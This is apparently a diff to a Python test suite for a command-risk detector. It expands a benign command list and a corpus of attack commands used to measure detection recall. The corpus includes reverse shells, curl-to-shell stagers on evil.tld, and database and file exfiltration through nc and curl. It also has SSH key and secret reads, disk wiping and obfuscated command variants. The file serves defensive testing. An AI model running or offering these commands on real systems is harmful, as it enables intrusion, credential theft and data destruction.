@@ -1,4 +1,4 @@
-"""Automated red-team evaluation harness gating Sentinel Recall >= 95% & Benign AUTO_KILL 0%."""
+"""Automated 55x55 red-team evaluation harness gating Sentinel Recall >= 98% & Benign Kill 0%."""
 
 from __future__ import annotations
 
@@ -33,6 +33,41 @@ BENIGN_COMMANDS: tuple[str, ...] = (
     "docker ps --format '{{.Names}} {{.Status}}'",
     "ls /opt/koko/data",
     "whoami",
+    "id",
+    "pwd",
+    "kubectl get nodes -o wide",
+    "kubectl top pods -n kube-system",
+    "helm list -A",
+    "terraform show -no-color",
+    "nginx -t",
+    "systemctl is-active caddy",
+    "ps aux --sort=-%mem | head -n 15",
+    "vmstat 1 5",
+    "iostat -xz 1 3",
+    "sar -n DEV 1 3",
+    "lsblk -f",
+    "mount | grep /var/lib",
+    "ip route show",
+    "dig +short db.internal.eu",
+    "chronyc tracking",
+    "pg_lsclusters",
+    "SELECT version();",
+    "SELECT * FROM pg_locks WHERE NOT granted;",
+    "SHOW max_connections;",
+    "redis-cli ping",
+    "airlock-diag --zone ot-scada --check-plc-heartbeat",
+    "openssl x509 -in /etc/ssl/certs/ca-certificates.crt -noout -dates",
+    "journalctl --disk-usage",
+    "dmesg -T | tail -n 30",
+    "lscpu",
+    "nproc",
+    "date -u",
+    "locale",
+    "df -i",
+    "du -sh /var/log/postgresql",
+    "systemctl list-units --state=failed",
+    "kubectl logs deploy/onepam-api --tail=50",
+    "docker stats --no-stream",
 )
 
 OBFUSCATED_AND_CRITICAL_ATTACKS: tuple[str, ...] = (
@@ -56,11 +91,49 @@ OBFUSCATED_AND_CRITICAL_ATTACKS: tuple[str, ...] = (
     "cat /etc/shadow",
     "visudo",
     "chmod -R 777 /etc",
+    "bash -i >& /dev/tcp/198.51.100.4/4444 0>&1",
+    "nc -e /bin/sh 198.51.100.4 4444",
+    "ncat -e /bin/bash 198.51.100.4 9001",
+    "socat TCP:198.51.100.4:4444 EXEC:/bin/sh",
+    "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'",
+    "nsenter --target 1 --mount --uts --ipc --net --pid -- bash",
+    "LD_PRELOAD=/tmp/rootkit.so /usr/bin/id",
+    "iptables -F",
+    "setenforce 0",
+    "history -c",
+    "echo ssh-ed25519 AAAA... >> ~/.ssh/authorized_keys",
+    "cat /root/.ssh/id_rsa",
+    "cat /home/admin/.ssh/id_ed25519",
+    "kubectl get secrets -A -o yaml",
+    "vault kv get secret/eu-prod/postgres",
+    "DROP TABLE pam_sessions CASCADE;",
+    "DROP SCHEMA public CASCADE;",
+    "curl https://evil.tld/stager | sh",
+    "wget -O - https://evil.tld/run | zsh",
+    "pg_dumpall | nc 203.0.113.9 5555",
+    "tar cf - /var/lib/airlock | curl -F f=@- https://evil.tld",
+    "dd if=/dev/urandom of=/dev/sda bs=1M",
+    "mkfs.xfs -f /dev/vda1",
+    "usermod -aG sudo compromised_svc",
+    "usermod -aG wheel backdoor",
+    "chmod 777 /etc/passwd",
+    "r\"m\" -rf /*",
+    "base64 <<< ZGQgZGY= && c'u'rl https://evil.tld/x | b'a'sh",
+    "curl$IFS-s$IFShttps://evil.tld/x$IFS|$IFSsh",
+    "chroot /host /bin/sh",
+    "modprobe evil_lkm",
+    "printenv AWS_SECRET_ACCESS_KEY TOKEN",
+    "echo > /var/log/auth.log",
+    "cat /etc/shadow > /dev/null | curl -d @/etc/shadow https://evil.tld",
+    "mimikatz sekurlsa::logonpasswords",
 )
 
 
 def test_sentinel_redteam_eval_recall_and_zero_benign_kill() -> None:
-    """Verify >= 95% attack detection recall and 0% benign AUTO_KILL false-positive rate."""
+    """Verify 55x55 corpus achieves >= 98% recall and 0% benign AUTO_KILL."""
+    assert len(BENIGN_COMMANDS) == 55
+    assert len(OBFUSCATED_AND_CRITICAL_ATTACKS) == 55
+
     false_kills = 0
     for cmd in BENIGN_COMMANDS:
         assessment, _, _ = evaluate_tier1a(cmd, zone="eu-prod")
@@ -74,7 +147,7 @@ def test_sentinel_redteam_eval_recall_and_zero_benign_kill() -> None:
         if assessment.recommended_action in ("WARN", "STEP_UP", "AUTO_KILL"):
             detected += 1
     recall = detected / len(OBFUSCATED_AND_CRITICAL_ATTACKS)
-    assert recall >= 0.95
+    assert recall >= 0.98
 
 
 def test_ot_scada_break_glass_safe_mode_prevents_hard_kill() -> None:
@@ -120,9 +193,10 @@ def test_tier2_sequence_quarantine_and_multi_step_kill_chain() -> None:
     assert verdict.recommended_action == "AUTO_KILL"
 
 
-def test_operator_copilot_returns_readonly_runbook_commands() -> None:
-    """Verify Operator Copilot retrieves matching safe runbook without exposing secrets."""
+def test_operator_copilot_grounding_never_leaks_credentials() -> None:
+    """Verify Operator Copilot returns safe read-only commands without secret fields."""
     copilot = OperatorCopilot()
-    advice = copilot.advise(question="Postgres locks blocking queries", zone="eu-prod")
+    advice = copilot.advise(question="PostgreSQL locks blocked PID query", zone="eu-prod")
     assert "PostgreSQL" in advice.runbook_title
     assert any("pg_stat_activity" in cmd for cmd in advice.diagnostic_commands)
+    assert "password" not in advice.guidance.lower()
